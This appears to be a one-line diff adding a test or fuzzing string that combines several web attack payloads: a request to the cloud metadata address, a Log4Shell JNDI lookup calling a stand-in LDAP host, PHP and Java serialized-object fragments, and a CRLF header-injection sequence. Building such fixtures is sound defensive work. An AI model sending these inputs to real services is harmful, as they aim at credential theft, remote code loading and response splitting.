@@ -1,0 +1,1 @@
+"/a?u=http://169.254.169.254/latest/x${jndi:ldap://a.example/b} O:8:"stdClass":0:{} rO0ABXNy %0d%0aSet-Cookie: a=b
